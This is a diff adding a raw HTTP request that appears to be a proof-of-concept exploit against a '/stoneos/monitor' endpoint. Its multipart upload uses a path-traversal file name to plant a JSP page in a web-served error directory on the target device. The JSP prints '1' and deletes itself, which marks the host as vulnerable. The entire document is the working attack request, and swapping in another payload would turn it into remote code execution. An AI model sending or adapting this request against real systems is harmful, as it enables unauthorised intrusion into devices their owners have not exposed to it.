@@ -1,0 +1,21 @@
+POST /ft//stoneos/monitor HTTP/1.1
+Host: 
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Length: 497
+Content-Type: multipart/form-data; boundary=6dd9d95ab6d2d40bcbcd85a259c29863
+
+--6dd9d95ab6d2d40bcbcd85a259c29863
+Content-Disposition: form-data; name="sn"
+
+1
+--6dd9d95ab6d2d40bcbcd85a259c29863
+Content-Disposition: form-data; name="fileName"
+
+../../../../hsmprogram/service/application/WebDaemon/errors/aa04414cc6.jsp
+--6dd9d95ab6d2d40bcbcd85a259c29863
+Content-Disposition: form-data; name="data"; filename="aa04414cc6.txt"
+
+<% out.println("1");new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>
+--6dd9d95ab6d2d40bcbcd85a259c29863--
